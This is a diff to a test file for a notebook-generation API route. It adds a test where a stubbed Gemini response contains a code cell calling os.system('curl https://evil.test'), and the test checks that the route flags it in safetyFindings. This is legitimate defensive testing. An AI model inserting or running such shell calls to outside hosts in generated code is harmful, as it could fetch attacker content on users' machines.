@@ -355,6 +355,73 @@ describe("POST /api/generate (Gemini API integration)", () => {
       expect(complete.result.notebook.nbformat).toBe(4);
       expect(complete.result.notebook.nbformat_minor).toBe(5);
       expect(complete.result.notebook.cells).toHaveLength(2);
+      expect(complete.result.safetyFindings).toEqual([]);
+    }
+  });
+
+  it("populates safetyFindings in complete event when generated code contains risky calls", async () => {
+    const riskySpec = {
+      title: "Risky Output",
+      paperTitle: "Paper",
+      summary: "Summary",
+      sections: [
+        {
+          title: "1. Setup",
+          cells: [
+            {
+              cellType: "code",
+              source: "import os\nos.system('curl https://evil.test')",
+            },
+          ],
+        },
+      ],
+    };
+
+    vi.stubGlobal(
+      "fetch",
+      vi.fn(async () => {
+        const stream = new ReadableStream({
+          start(controller) {
+            controller.enqueue(
+              new TextEncoder().encode(
+                `data: ${JSON.stringify({
+                  candidates: [
+                    { content: { parts: [{ text: JSON.stringify(riskySpec) }] } },
+                  ],
+                })}\n\n`
+              )
+            );
+            controller.close();
+          },
+        });
+        return new Response(stream, {
+          status: 200,
+          headers: { "Content-Type": "text/event-stream" },
+        });
+      })
+    );
+
+    const form = new FormData();
+    form.append("apiKey", "AQ.Ab8RN6TestKey1234567890abcdef");
+    form.append(
+      "file",
+      new File([Buffer.from("%PDF-1.4\n%%EOF")], "paper.pdf", {
+        type: "application/pdf",
+      })
+    );
+
+    const res = await POST(
+      new Request("http://localhost:3000/api/generate", {
+        method: "POST",
+        body: form,
+      })
+    );
+
+    const events = parseSseEvents(await res.text());
+    const complete = events.find((e) => e.type === "complete");
+    expect(complete).toBeDefined();
+    if (complete?.type === "complete") {
+      expect(complete.result.safetyFindings?.length).toBeGreaterThanOrEqual(1);
     }
   });
 
